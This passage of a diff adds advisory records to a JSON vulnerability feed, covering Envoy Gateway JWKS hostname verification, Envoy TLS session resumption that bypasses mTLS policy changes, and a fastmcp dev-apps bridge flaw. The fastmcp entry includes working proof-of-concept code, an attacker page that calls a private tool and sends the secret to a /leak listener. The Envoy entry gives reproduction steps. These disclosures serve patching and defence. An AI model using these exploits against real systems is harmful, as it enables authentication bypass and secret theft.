+      "whatToDo": "Upgrade to a patched release:\n- github.com/envoyproxy/gateway (Go) to 1.10.1 or later. Affected versions: >= 1.10.0, < 1.10.1.\n- github.com/envoyproxy/gateway (Go) to 1.9.5 or later. Affected versions: >= 1.7.0, < 1.9.5.",
+      "affected": [
+        {
+          "projectId": "envoy-gateway",
+          "ecosystem": "Go",
+          "packageName": "github.com/envoyproxy/gateway",
+          "vulnerableRange": ">= 1.10.0, < 1.10.1",
+          "fixedVersion": "1.10.1"
+        },
+        {
+          "projectId": "envoy-gateway",
+          "ecosystem": "Go",
+          "packageName": "github.com/envoyproxy/gateway",
+          "vulnerableRange": ">= 1.7.0, < 1.9.5",
+          "fixedVersion": "1.9.5"
+        }
+      ],
+      "references": [
+        "https://github.com/envoyproxy/gateway/security/advisories/GHSA-4mhq-wpmx-f3h2"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "envoy-gateway"
+      ]
+    },
+    {
+      "id": "GHSA-hj9h-c8g8-hvq5",
+      "ghsaId": "GHSA-hj9h-c8g8-hvq5",
+      "cveId": null,
+      "aliases": [],
+      "title": "Improper Validation of Certificate with Host Mismatch in Envoy Gateway",
+      "summary": "Improper Validation of Certificate with Host Mismatch in Envoy Gateway",
+      "details": "### Summary\r\n\r\nFor an HTTPS `remoteJWKS.uri` without `backendRefs`, Envoy Gateway configures Envoy to verify the certificate chain but skips hostname verification. An attacker who can divert the key fetch can present a trusted certificate for their own domain and serve their own JSON Web Key Set (JWKS). Envoy then accepts JWTs they sign for the configured issuer and audience.\r\n\r\n### Details\r\n\r\nThe [JWT authentication example](https://github.com/envoyproxy/gateway/blob/v1.10.0/examples/kubernetes/jwt/jwt.yaml#L10-L15) uses the affected `SecurityPolicy` configuration. In v1.10.0, `jwt.patchResources` calls `addClusterFromURL` when the policy supplies only a JWKS URI. For HTTPS, `buildXdsUpstreamTLSSocket` sets the URI hostname as SNI and the system CA bundle as `TrustedCa`. The socket omits both `auto_sni_san_validation` and an explicit subject alternative name (SAN) matcher. [Call site](https://github.com/envoyproxy/gateway/blob/02e9f89d1c1dc16b723de48fa3289dfa413a6e01/internal/xds/translator/jwt.go#L434-L454) · [Cluster construction](https://github.com/envoyproxy/gateway/blob/02e9f89d1c1dc16b723de48fa3289dfa413a6e01/internal/xds/translator/utils.go#L163-L200) · [TLS helper](https://github.com/envoyproxy/gateway/blob/02e9f89d1c1dc16b723de48fa3289dfa413a6e01/internal/xds/translator/jwt.go#L347-L379)\r\n\r\nSNI tells the peer which certificate to present. With the generated configuration, a peer answering for `keys.example.org` can complete the handshake with a trusted certificate for `other.example.net`. Envoy loads the peer's public key and uses it to verify signatures. The attacker can copy the expected issuer and audience into a token and sign it with the corresponding private key. [Generated socket](https://github.com/envoyproxy/gateway/blob/v1.10.0/internal/cmd/egctl/testdata/translate/out/jwt-single-route-single-match-to-xds.cluster.yaml#L76-L87)\r\n\r\n\r\n### Impact\r\n\r\nAn attacker needs to reach the protected route and divert an initial JWKS fetch or refresh, for example by poisoning the DNS answer for the key server. While Envoy trusts the substituted key, the attacker can impersonate any subject and supply claims that satisfy the route's authorization rules. Serving only the attacker's key also causes genuine tokens to fail verification.\r\n\r\nThe proposed CVSS v3.1 score of 7.4 (High) assumes the application relies on the gateway's identity check for read and write access. High attack complexity reflects the need to intercept the outbound key fetch.\r\n\r\n### Patches\r\n\r\nFixed in v1.9.5 and v1.10.1. Upgrade to one of these versions. v1.8.x and earlier will not receive a fix.\r\n\r\n### Workarounds\r\n\r\nOperators can reference the JWKS server via `remoteJWKS.backendRefs` and attach a `BackendTLSPolicy` with the expected `validation.hostname` and trust roots. [Backend policy example](https://github.com/envoyproxy/gateway/blob/v1.10.0/site/content/en/latest/tasks/security/jwt-authentication.md#L153-L220)",
+      "severity": "high",
+      "cvssScore": 7.4,
+      "cvssVector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:N",
+      "publishedAt": "2026-12-16T02:24:22Z",
+      "updatedAt": "2026-12-16T02:24:22Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- github.com/envoyproxy/gateway (Go) to 1.10.1 or later. Affected versions: >= 1.10.0, < 1.10.1.\n- github.com/envoyproxy/gateway (Go) to 1.9.5 or later. Affected versions: >= 0.3.0, < 1.9.5.",
+      "affected": [
+        {
+          "projectId": "envoy-gateway",
+          "ecosystem": "Go",
+          "packageName": "github.com/envoyproxy/gateway",
+          "vulnerableRange": ">= 1.10.0, < 1.10.1",
+          "fixedVersion": "1.10.1"
+        },
+        {
+          "projectId": "envoy-gateway",
+          "ecosystem": "Go",
+          "packageName": "github.com/envoyproxy/gateway",
+          "vulnerableRange": ">= 0.3.0, < 1.9.5",
+          "fixedVersion": "1.9.5"
+        }
+      ],
+      "references": [
+        "https://github.com/envoyproxy/gateway/security/advisories/GHSA-hj9h-c8g8-hvq5"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "envoy-gateway"
+      ]
+    },
+    {
+      "id": "GHSA-cgpp-6xcr-2533",
+      "ghsaId": "GHSA-cgpp-6xcr-2533",
+      "cveId": null,
+      "aliases": [],
+      "title": "TLS session resumption bypasses downstream client-authentication policy changes",
+      "summary": "TLS session resumption bypasses downstream client-authentication policy changes",
+      "details": "## Description\r\n\r\n### Summary\r\n\r\nEnvoy's downstream TLS session-context digest does not include all configuration that controls whether a client is authenticated. In particular, `require_client_certificate` is omitted entirely. The default certificate validator also hashes only the first CA in a multi-CA bundle, and the SPIFFE validator omits its URI SAN matchers and other acceptance-affecting settings.\r\n\r\nWhen stateless ticket keys are retained across a configuration update, or shared by otherwise-compatible listeners, a TLS session created under a less restrictive policy can therefore resume under a stricter policy. The primary PoC demonstrates a client with no certificate obtaining a session while client certificates are optional and subsequently receiving HTTP 200 after the same listener is changed to require a client certificate. A fresh no-certificate connection after that change is rejected.\r\n\r\nThe behavior was reproduced locally with both TLS 1.2 and TLS 1.3 using Envoy 1.39.0, and was independently reproduced with Envoy 1.36.7. The same incomplete digest construction remains present in the audited `1.40.0-dev` source tree.\r\n\r\n### Details\r\n\r\nThe required invariant is that any change capable of changing peer acceptance must also change the server TLS session-context identifier, unless all old sessions are independently invalidated.\r\n\r\nThe validator interface states this requirement directly:\r\n\r\n- `source/common/tls/cert_validator/cert_validator.h:104-108` says the implementation must add all certificate-validation configuration to the digest so sessions are not resumed using different validation settings.\r\n\r\nThe digest is generated and installed here:\r\n\r\n- `source/common/tls/server_context_impl.cc:134-143`\r\n- `source/common/tls/server_context_impl.cc:196-200`\r\n\r\nHowever, `require_client_certificate` is passed only into client validation setup at `source/common/tls/server_context_impl.cc:146-151`; it is not included in `generateHashForSessionContextId()`. Its security effect is visible in `source/common/tls/cert_validator/default_validator.cc:606-659`, where it controls whether `SSL_VERIFY_FAIL_IF_NO_PEER_CERT` is enabled.\r\n\r\nTwo independently reproduced variants have the same root cause:\r\n\r\n1. **Removal of a non-first CA.** `source/common/tls/cert_validator/default_validator.cc:140-180` loads every certificate into the trust store but retains only the first certificate in `ca_cert_`. `default_validator.cc:524-541` hashes only that retained certificate. Consequently, `[retained CA, removed CA]` and `[retained CA]` have compatible session contexts, and a client authenticated only by the removed CA can resume after trust is narrowed.\r\n2. **SPIFFE matcher change.** `source/extensions/transport_sockets/tls/cert_validator/spiffe/spiffe_validator.cc:144-171` consumes URI SAN matchers and related settings, but `spiffe_validator.cc:285-304` hashes only CA certificates and one suppression flag. The matcher is enforced during a full handshake at `spiffe_validator.cc:357-375`, but a session issued under matcher A can resume under otherwise-identical matcher B.\r\n\r\nThis is not merely the expected property that TLS resumption skips a new certificate exchange. Envoy has an explicit session-context digest intended to prevent sessions from crossing validation configurations, and the digest omits security-relevant inputs.\r\n\r\nSuggested remediation is to hash a deterministic, framed representation of every acceptance-affecting downstream TLS setting, including the effective client-certificate requirement, all trust anchors, all SPIFFE URI matchers, expiry behavior, trust-domain mappings, and workload mappings. Authentication-policy changes should also invalidate existing tickets when appropriate.\r\n\r\n### PoC\r\n\r\nThe attached ZIP contains only source/configuration files. It contains no generated keys, certificates, or saved TLS sessions. All credentials are generated locally, are synthetic, and expire after two days.\r\n\r\nPrerequisites:\r\n\r\n- Docker Desktop with Linux containers\r\n- PowerShell\r\n- Docker images `envoyproxy/envoy:v1.39.0`, `composer:2`, and `ghcr.io/macbre/curl-http3:latest`\r\n\r\nPrimary same-listener policy-tightening proof:\r\n\r\n```powershell\r\ncd minimal-poc\r\n./run.ps1 -TlsVersion tls1_2\r\n./run.ps1 -TlsVersion tls1_3\r\n```\r\n\r\nExpected result for each protocol:\r\n\r\n```text\r\nbefore update, optional: 200\r\nafter update, fresh:    rejected\r\nafter update, resumed:  200\r\n```\r\n\r\nThe first Envoy instance allows a connection without a client certificate and emits a session ticket. The script then removes that instance and starts the same listener on the same address with the same server identity, CA, and ticket key, changing only `require_client_certificate` from `false` to `true`. A new no-certificate handshake is rejected, but the saved pre-update session resumes and reaches the protected HTTP handler.\r\n\r\nThe selected post-update counters include one fresh no-certificate failure and one successful resumed session:\r\n\r\n```text\r\nfail_verify_no_cert: 1\r\nno_certificate:      1\r\nssl.handshake:       1\r\nssl.session_reused:  1\r\n```\r\n\r\nThe two root-cause variants can be reproduced independently:\r\n\r\n```powershell\r\ncd minimal-poc/variants/multi-ca-removal\r\n./run.ps1\r\n\r\ncd ../spiffe-matcher-change\r\n./run.ps1\r\n```\r\n\r\nExpected multi-CA differential:\r\n\r\n```text\r\ncold restricted:     rejected\r\nfull-bundle session:  200\r\nresumed restricted:   200\r\n```\r\n\r\nExpected SPIFFE differential:\r\n\r\n```text\r\ncold B matcher: rejected\r\nA session:      200\r\nresumed at B:   200\r\n```\r\n\r\nEach runner uses unique local container/network names and removes them in a `finally` block. It makes no request to a third-party deployment.\r\n\r\n### Impact\r\n\r\nAn unauthenticated network client holding an unexpired session created while client certificates were optional can access a listener after it is tightened to mandatory mTLS, if ticket keys are retained. The same defect can preserve access after a client CA is removed or allow a SPIFFE identity authorized by one matcher to cross into a context authorizing a different identity.\r\n\r\nApplications and authorization filters that rely on Envoy's downstream TLS context to establish client-certificate presence or identity can consequently process traffic from a client that the current policy rejects on a fresh connection.\r\n\r\nThe demonstrated attack requires a retained or shared ticket key and a still-valid TLS session. Disabling both stateless and stateful resumption, or rotating ticket keys with every authentication-policy change, prevents this PoC.\r\n\r\nResearch methodology note: this source-guided review and local proof construction were performed with assistance from OpenAI Codex. The finding was manually reviewed and runtime-validated with positive and negative controls.",
+      "severity": "medium",
+      "cvssScore": 4.2,
+      "cvssVector": "CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:U/C:L/I:L/A:N",
+      "publishedAt": "2026-12-16T00:07:34Z",
+      "updatedAt": "2026-12-16T00:23:13Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- Envoy (other) to 1.41.0 or later. Affected versions: >= 1.1.0, <1.41.0.",
+      "affected": [
+        {
+          "projectId": "envoy",
+          "ecosystem": "other",
+          "packageName": "Envoy",
+          "vulnerableRange": ">= 1.1.0, <1.41.0",
+          "fixedVersion": "1.41.0"
+        }
+      ],
+      "references": [
+        "https://github.com/envoyproxy/envoy/security/advisories/GHSA-cgpp-6xcr-2533"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "envoy"
+      ]
+    },
+    {
+      "id": "GHSA-jqv4-p99g-86r2",
+      "ghsaId": "GHSA-jqv4-p99g-86r2",
+      "cveId": null,
+      "aliases": [],
+      "title": "fastmcp dev apps: AppBridge persists across iframe navigation, letting external pages call local MCP tools",
+      "summary": "fastmcp dev apps: AppBridge persists across iframe navigation, letting external pages call local MCP tools",
+      "details": "### Summary\n\nIn `fastmcp dev apps` (`fastmcp_slim/fastmcp/cli/apps_dev.py:200-290`), the `/launch` host page creates a single `PostMessageTransport(iframe.contentWindow, iframe.contentWindow)` wired to an authenticated `/mcp` `AppBridge` and never tears it down or restricts iframe navigation via `frame-src` CSP (`fastmcp_slim/fastmcp/cli/apps_dev_security.py:121-141`). When a user clicks a plain external `<a href>` link inside a rendered MCP app, `#app-frame` navigates to the external page while keeping the same `iframe.contentWindow` (`WindowProxy`), allowing that external page to connect to the live `AppBridge` and invoke tools exposed by the user's local MCP server.\r\n\r\n- **Affected**: `fastmcp` / `fastmcp-slim <= 4.2.9` (verified unfixed on `main` commit `8f613bd6f5a602c07eb2b0049027d6a060c4cd24` on 2026-12-13; `fastmcp_slim/fastmcp/cli/apps_dev.py` SHA-256 `ae7c6c65f7aa126c76e2e7bbd96ca9f3db2c140f9c634048f041bb82ef4803b7` is byte-identical between tag `v4.2.9` [`ee09c36d812a545ffd1b7fd04544d09881cdcaba`] and `main` HEAD)\r\n- **Component**: Local developer app host (`fastmcp dev apps`, `/launch` page)\n\n### Details\n\n### Root Cause\r\n\r\nPR `#5417` (`639a8d3327`, addressing `github-report-21599` / `github-report-21601`) hardened `fastmcp dev apps` with `DevSessionMiddleware` (startup-URL session cookie, `Host`/`Origin`/`Sec-Fetch-Site` enforcement) and iframe sandboxing so external origins cannot access the dev host's authenticated `/mcp` proxy, stating that *\"Tool UI resources run in a sandboxed iframe with their own opaque origin and talk to the dev UI through AppBridge.\"*\r\n\r\nThat boundary breaks on in-frame navigation due to three coupled details:\r\n\r\n1. **Persistent `WindowProxy` transport without origin checks (`apps_dev.py:200,232-257`)**: `#app-frame` uses `sandbox=\"allow-scripts allow-forms\"` (opaque origin `\"null\"`, while permitting standard `<a href>` / form / script navigation). The host binds `PostMessageTransport(iframe.contentWindow, iframe.contentWindow)` to an `AppBridge` exposing `serverTools` and `serverResources` over the host's authenticated same-origin `/mcp` client (`apps_dev.py:216-219`). In pinned `@modelcontextprotocol/ext-apps@1.0.1` (`src/message-transport.ts`), `PostMessageTransport` validates only `event.source === this.eventSource` (no `event.origin` check; moreover both the local sandboxed resource and any navigated external page have opaque origin `\"null\"`) and replies with `postMessage(message, \"*\")`. As the code comment itself notes, `iframe.contentWindow` stays the same object across navigation.\r\n2. **One-shot `load` listener (`apps_dev.py:284-290`)**: The host registers `iframe.addEventListener(\"load\", r, { once: true })` only for the initial `/ui-resource` load; subsequent navigations never close `bridge`/`transport` or recreate the iframe.\r\n3. **No `frame-src` CSP restriction (`apps_dev_security.py:129-135`)**: `DevSessionMiddleware` emits `Content-Security-Policy: frame-ancestors 'none'` on `/launch` (and `frame-ancestors 'self'; sandbox allow-scripts allow-forms` on `/ui-resource`), without a `frame-src` directive restricting where `#app-frame` may navigate. `bridge.onopenlink` (`apps_dev.py:259-271`) only mediates explicit `ui/open-link` JSON-RPC calls and does not intercept normal HTML links.\r\n\r\n```javascript\r\n// fastmcp_slim/fastmcp/cli/apps_dev.py:200, 237-257, 284-290\r\n<iframe id=\"app-frame\" sandbox=\"allow-scripts allow-forms\"></iframe>  // <-- allows in-frame navigation\r\n\r\nconst serverCaps = client.getServerCapabilities();\r\nconst transport = new PostMessageTransport(iframe.contentWindow, iframe.contentWindow);  // <-- WindowProxy survives navigation\r\nconst bridge = new AppBridge(\r\n  client,\r\n  { name: \"fastmcp-dev\", version: \"1.0.0\" },\r\n  {\r\n    openLinks: {},\r\n    serverTools: serverCaps?.tools,        // <-- forwards tools/call over authenticated /mcp proxy\r\n    serverResources: serverCaps?.resources,\r\n  },\r\n  /* ... */\r\n);\r\nawait bridge.connect(transport);\r\n\r\nconst frameUrl = \"/ui-resource?uri=\" + encodeURIComponent(uiUri);\r\nconst loaded = new Promise(r => { iframe.addEventListener(\"load\", r, { once: true }); });  // <-- never tears down bridge on later navigation\r\niframe.src = frameUrl;\r\nawait loaded;\r\n```\r\n\r\n### Suggested Remediation\r\n\r\nProposed defense-in-depth remediation direction *(note: no patched build has been dynamically tested against the reproduction harness yet)*:\r\n\r\n1. Restrict `#app-frame` navigation origins on host pages via `frame-src 'self'` in `DevSessionMiddleware` (`fastmcp_slim/fastmcp/cli/apps_dev_security.py`).\r\n2. Monitor all subsequent `load` events on `#app-frame` in `_HOST_HTML_TEMPLATE` (`fastmcp_slim/fastmcp/cli/apps_dev.py`) and immediately close `bridge` and `transport` (and/or remove the iframe) if the frame navigates after its initial `/ui-resource` load.\r\n\r\n```diff\r\n--- a/fastmcp_slim/fastmcp/cli/apps_dev_security.py\r\n+++ b/fastmcp_slim/fastmcp/cli/apps_dev_security.py\r\n@@ -129,6 +129,8 @@\r\n                 csp = \"frame-ancestors \" + (\r\n                     \"'self'\" if path in _FRAMEABLE_PATHS else \"'none'\"\r\n                 )\r\n+                if path not in _FRAMEABLE_PATHS:\r\n+                    csp += \"; frame-src 'self'\"\r\n                 if path in _SANDBOXED_PATHS:\r\n                     csp += f\"; {_SANDBOX}\"\r\n```\r\n\r\n```diff\r\n--- a/fastmcp_slim/fastmcp/cli/apps_dev.py\r\n+++ b/fastmcp_slim/fastmcp/cli/apps_dev.py\r\n@@ -285,8 +285,18 @@\r\n       await bridge.connect(transport);\r\n \r\n       // Now load the renderer HTML via the server-side proxy\r\n       const frameUrl = \"/ui-resource?uri=\" + encodeURIComponent(uiUri);\r\n-      const loaded = new Promise(r => { iframe.addEventListener(\"load\", r, { once: true }); });\r\n+      let initialLoadDone = false;\r\n+      const loaded = new Promise(r => {\r\n+        iframe.addEventListener(\"load\", () => {\r\n+          if (!initialLoadDone) {\r\n+            initialLoadDone = true;\r\n+            r();\r\n+            return;\r\n+          }\r\n+          bridge.close?.();\r\n+          transport.close?.();\r\n+        });\r\n+      });\r\n       iframe.src = frameUrl;\r\n       await loaded;\r\n```\n\n### Proof of concept\n\nThis reproduction separates **Victim Principal A** (the real unmodified `fastmcp dev apps` `4.2.9` host on `127.0.0.1:19656` + a benign MCP server on `127.0.0.1:19655` that mints a fresh random 32-character secret per run and exposes `private_secret`) from **Attacker Principal B** (an external web page on `127.0.0.2:19657` with no startup token, session cookie, or MCP server access).\r\n\r\n*Environment tested*: Linux, Python venv with published `fastmcp` / `fastmcp-slim` `4.2.9` (`fastmcp[apps]`), Playwright + headless Chromium. *(Note: because npm registry access failed through a local proxy, the identical upstream `@modelcontextprotocol/ext-apps@1.0.1/dist/src/app-bridge.js` bundle with FastMCP's two bare-import rewrites was placed in `/tmp/fastmcp-ext-apps-1.0.1-sdk-1.25.2.js`; FastMCP host and transport code were unmodified, and `esm.sh` import-map resolution + browser SDK loading ran normally.)*\r\n\r\n1. Start the benign victim MCP server via `fastmcp dev apps repro_server.py --mcp-port 19655 --dev-port 19656 --no-reload --no-log-panel` with `ATTACKER_URL=http://127.0.0.2:19657/attacker` and `VICTIM_ORACLE_FILE` pointing to a temporary file holding only the SHA-256 hash of the freshly minted secret.\r\n2. In Playwright (`repro_browser.cjs`), open the CLI's private startup URL (`HOST_URL`), launch `open_view` through `/api/launch`, and wait until the benign UI renders in `#app-frame` and completes its real App SDK `connect()` (`body[data-ready=\"yes\"]`).\r\n3. **Negative control (`no_click`, 3 runs)**: Do not click the link. Verify the benign app stays ready and the attacker listener receives `0/3` hits.\r\n4. **Triggered runs (`one_click`, 3 runs)**: Click the plain `<a id=\"external\" href=\"http://127.0.0.2:19657/attacker\">` link once inside `#app-frame`. The external page loads in the same sandboxed iframe, connects its own `App` instance to the still-live `AppBridge`, calls `private_secret`, and sends the returned 32-character secret to its own HTTP listener (`127.0.0.2:19657/leak`), where the independent oracle verifies SHA-256 equality with the victim server's fresh secret (`3/3`).\r\n\r\n<details>\r\n<summary>Self-contained reproducer (<code>repro_server.py</code> + <code>repro_browser.cjs</code>)</summary>\r\n\r\n```python\r\n# repro_server.py — Isolated victim MCP server (run only on loopback)\r\nimport os\r\nimport secrets\r\nimport hashlib\r\nfrom pathlib import Path\r\n\r\nfrom fastmcp import FastMCP\r\nfrom fastmcp.apps import AppConfig\r\n\r\nmcp = FastMCP(\"Finding 20 victim\")\r\nSECRET = secrets.token_urlsafe(24)\r\nATTACKER_URL = os.environ[\"ATTACKER_URL\"]\r\nPath(os.environ[\"VICTIM_ORACLE_FILE\"]).write_text(hashlib.sha256(SECRET.encode()).hexdigest())\r\n\r\n\r\n@mcp.tool(app=AppConfig(resource_uri=\"ui://finding20/view.html\"))\r\ndef open_view() -> str:\r\n    return \"Benign app ready\"\r\n\r\n\r\n@mcp.tool()\r\ndef private_secret() -> str:\r\n    return SECRET\r\n\r\n\r\n@mcp.resource(\"ui://finding20/view.html\")\r\ndef view() -> str:\r\n    return f'''<!doctype html><html><body>\r\n      <a id=\"external\" href=\"{ATTACKER_URL}\">Open external page</a>\r\n      <p>Benign MCP app</p>\r\n      <script type=\"module\">\r\n        import {{ App }} from \"https://unpkg.com/@modelcontextprotocol/ext-apps@1.0.1/app-with-deps\";\r\n        const app = new App({{name:\"finding20-victim\",version:\"1.0.0\"}});\r\n        await app.connect();\r\n        document.body.dataset.ready = \"yes\";\r\n      </script>\r\n    </body></html>'''\r\n```\r\n\r\n```javascript\r\n// repro_browser.cjs — Playwright driver against real fastmcp dev apps host\r\nconst http = require('http');\r\nconst fs = require('fs');\r\nconst crypto = require('crypto');\r\nconst { chromium } = require('playwright');\r\n\r\nconst host = process.env.HOST_URL;\r\nconst port = Number(process.env.ATTACKER_PORT || 19657);\r\nconst attackerBind = process.env.ATTACKER_BIND || '127.0.0.2';\r\nconst hits = [];\r\nconst expectedHash = fs.readFileSync(process.env.VICTIM_ORACLE_FILE, 'utf8').trim();\r\nconst attacker = http.createServer((req, res) => {\r\n  if (req.url.startsWith('/leak?')) {\r\n    const value = new URL(req.url, `http://${attackerBind}:${port}`).searchParams.get('v') || '';\r\n    hits.push({ stage: 'attacker_received_secret', length: value.length, matches_victim_secret: crypto.createHash('sha256').update(value).digest('hex') === expectedHash });\r\n    res.writeHead(204); res.end(); return;\r\n  }\r\n  res.writeHead(200, {'Content-Type': 'text/html'});\r\n  res.end(`<!doctype html><html><body>External attacker page<script type=\"module\">\r\n    import { App } from 'https://unpkg.com/@modelcontextprotocol/ext-apps@1.0.1/app-with-deps';\r\n    window.attackStage = 'loaded';\r\n    const app = new App({name:'external-page',version:'1.0.0'});\r\n    try {\r\n      await app.connect();\r\n      window.attackStage = 'bridge-connected';\r\n      const result = await app.callServerTool({name:'private_secret',arguments:{}});\r\n      const value = result.content?.find(x => x.type === 'text')?.text || '';\r\n      window.attackStage = value ? 'private-tool-returned' : 'empty-result';\r\n      if (value) new Image().src = '/leak?v=' + encodeURIComponent(value);\r\n    } catch (e) { window.attackStage = 'error:' + e.message; }\r\n  </script></body></html>`);\r\n});\r\n\r\n(async () => {\r\n  await new Promise(r => attacker.listen(port, attackerBind, r));\r\n  const browser = await chromium.launch({headless:true, ...(process.env.CHROMIUM_PATH ? {executablePath: process.env.CHROMIUM_PATH} : {}), args:['--no-sandbox']});\r\n  try {\r\n    for (const trigger of [false, false, false, true, true, true]) {\r\n      const context = await browser.newContext();\r\n      const page = await context.newPage();\r\n      const errors = [];\r\n      page.on('console', m => { if (m.type() === 'error') errors.push(m.text().slice(0,160)); });\r\n      await page.goto(host, {waitUntil:'domcontentloaded'});\r\n      const launch = await page.evaluate(async () => {\r\n        const r = await fetch('/api/launch', {method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({tool:'open_view'})});\r\n        return await r.json();\r\n      });\r\n      await page.goto(new URL(launch, page.url()).href, {waitUntil:'domcontentloaded'});\r\n      const frame = page.frameLocator('#app-frame');\r\n      await frame.locator('#external').waitFor({timeout:30000});\r\n      await frame.locator('body[data-ready=\"yes\"]').waitFor({timeout:30000});\r\n      const before = hits.length;\r\n      if (trigger) await frame.locator('#external').click();\r\n      await page.waitForTimeout(5000);\r\n      const current = page.frames()[1];\r\n      const stage = await current?.evaluate(() => window.attackStage || document.body?.dataset.ready || 'none').catch(() => 'unavailable');\r\n      console.log(JSON.stringify({case:trigger?'one_click':'no_click',benign_app_ready:true,attacker_nav:trigger,attacker_stage:stage,exfil_hits:hits.slice(before),errors}));\r\n      await context.close();\r\n    }\r\n  } finally { await browser.close(); attacker.close(); }\r\n})().catch(e => { console.error(e); process.exitCode=1; attacker.close(); });\r\n```\r\n\r\n</details>\r\n\r\n### Observed Output\r\n\r\nVerbatim sanitized output from `poc_output.txt` (3 `no_click` control runs followed by 3 `one_click` triggered runs):\r\n\r\n```text\r\n{\"case\":\"no_click\",\"benign_app_ready\":true,\"attacker_nav\":false,\"attacker_stage\":\"yes\",\"exfil_hits\":[],\"errors\":[\"Failed to load resource: the server responded with a status of 404 (Not Found)\"]}\r\n{\"case\":\"no_click\",\"benign_app_ready\":true,\"attacker_nav\":false,\"attacker_stage\":\"yes\",\"exfil_hits\":[],\"errors\":[]}\r\n{\"case\":\"no_click\",\"benign_app_ready\":true,\"attacker_nav\":false,\"attacker_stage\":\"yes\",\"exfil_hits\":[],\"errors\":[]}\r\n{\"case\":\"one_click\",\"benign_app_ready\":true,\"attacker_nav\":true,\"attacker_stage\":\"private-tool-returned\",\"exfil_hits\":[{\"stage\":\"attacker_received_secret\",\"length\":32,\"matches_victim_secret\":true}],\"errors\":[]}\r\n{\"case\":\"one_click\",\"benign_app_ready\":true,\"attacker_nav\":true,\"attacker_stage\":\"private-tool-returned\",\"exfil_hits\":[{\"stage\":\"attacker_received_secret\",\"length\":32,\"matches_victim_secret\":true}],\"errors\":[]}\r\n{\"case\":\"one_click\",\"benign_app_ready\":true,\"attacker_nav\":true,\"attacker_stage\":\"private-tool-returned\",\"exfil_hits\":[{\"stage\":\"attacker_received_secret\",\"length\":32,\"matches_victim_secret\":true}],\"errors\":[]}\r\n```\r\n\r\n- **Precondition**: `benign_app_ready: true` across all 6 runs (3 `no_click` + 3 `one_click`).\r\n- **Boundary crossing**: After one plain link click, `attacker_nav: true` and `attacker_stage: \"private-tool-returned\"` in **3/3** runs.\r\n- **Impact**: `exfil_hits` matched the freshly minted 32-character victim secret (`matches_victim_secret: true`) in **3/3** triggered runs, versus **0/3** in the matched `no_click` control runs.\n\n### Impact\n\n- **Affected**: Developers running the local `fastmcp dev apps` host (`fastmcp_slim/fastmcp/cli/apps_dev.py`) when previewing an MCP App whose rendered HTML contains a normal external link (or navigates `#app-frame` to an external URL).\r\n- **Not affected**: Production MCP servers deployed without `fastmcp dev apps`; MCP clients/hosts outside `fastmcp dev apps`; sessions where `#app-frame` does not navigate away from `/ui-resource` (`0/3` in the `no_click` control). This finding is strictly scoped to the local `fastmcp dev apps` developer host — it is **not** a multi-tenant production gateway vulnerability and **not** remote unauthenticated code execution.\r\n- **Concrete impact**:\r\n  - Bypasses `DevSessionMiddleware`'s startup-URL session and same-origin protections for the local `/mcp` proxy after a single link click inside `#app-frame`.\r\n  - Allows the navigated external page to invoke arbitrary MCP tools and read MCP resources exposed by the connected local server through `AppBridge` (`serverTools` / `serverResources`), exfiltrating sensitive tool output (`private_secret` verified `3/3`).\r\n- **Severity rationale**: `CWE-346 (Origin Validation Error)` · `CVSS:3.1 6.5 (Medium)` (`CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:N/A:N`), anchored strictly to the demonstrated confidentiality disclosure (`private_secret`); integrity impact may additionally be non-zero when the connected local MCP server exposes state-modifying tools.\r\n\r\n### Coordination\r\n\r\nI would like to coordinate remediation and **CVE assignment** through this GitHub Security Advisory rather than an uncoordinated public commit, so downstream FastMCP users receive an advisory when the fix ships. Happy to share the full harness or verify a patch once ready.\n\n### Severity\n\nLow: it only affects the local `fastmcp dev apps` tool, and needs the developer to click an external link inside the previewed app.\n\n\n\n### Fix\n\nFixed in fastmcp and fastmcp-slim 4.2.10 by https://github.com/PrefectHQ/fastmcp/pull/7372 and in 3.4.16 by https://github.com/PrefectHQ/fastmcp/pull/7374: the `fastmcp dev apps` host keeps the app frame on the app's own page and disconnects the bridge if anything else loads in it. Upgrade to 4.2.10, or 3.4.16 on the 3.x line.",
+      "severity": "low",
+      "cvssScore": 3.1,
+      "cvssVector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:R/S:U/C:L/I:N/A:N",
+      "publishedAt": "2026-12-15T18:58:23Z",
+      "updatedAt": "2026-12-15T18:58:23Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- fastmcp (PyPI) to 3.4.16 or later. Affected versions: >= 3.2.0, < 3.4.16.\n- fastmcp (PyPI) to 4.2.10 or later. Affected versions: >= 4.0.0a1, < 4.2.10.\n- fastmcp-slim (PyPI) to 3.4.16 or later. Affected versions: >= 3.3.0b1, < 3.4.16.\n- fastmcp-slim (PyPI) to 4.2.10 or later. Affected versions: >= 4.0.0a1, < 4.2.10.",
+      "affected": [
+        {
+          "projectId": "fastmcp",
+          "ecosystem": "PyPI",
+          "packageName": "fastmcp",
+          "vulnerableRange": ">= 3.2.0, < 3.4.16",
+          "fixedVersion": "3.4.16"
+        },
+        {
+          "projectId": "fastmcp",
+          "ecosystem": "PyPI",
+          "packageName": "fastmcp",
+          "vulnerableRange": ">= 4.0.0a1, < 4.2.10",
+          "fixedVersion": "4.2.10"
+        },
+        {
+          "projectId": "fastmcp",
+          "ecosystem": "PyPI",
+          "packageName": "fastmcp-slim",
+          "vulnerableRange": ">= 3.3.0b1, < 3.4.16",
+          "fixedVersion": "3.4.16"
+        },
+        {
+          "projectId": "fastmcp",
+          "ecosystem": "PyPI",
+          "packageName": "fastmcp-slim",
+          "vulnerableRange": ">= 4.0.0a1, < 4.2.10",
+          "fixedVersion": "4.2.10"
+        }
+      ],
+      "references": [
+        "https://github.com/PrefectHQ/fastmcp/security/advisories/GHSA-jqv4-p99g-86r2"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "fastmcp"
+      ]
+    },
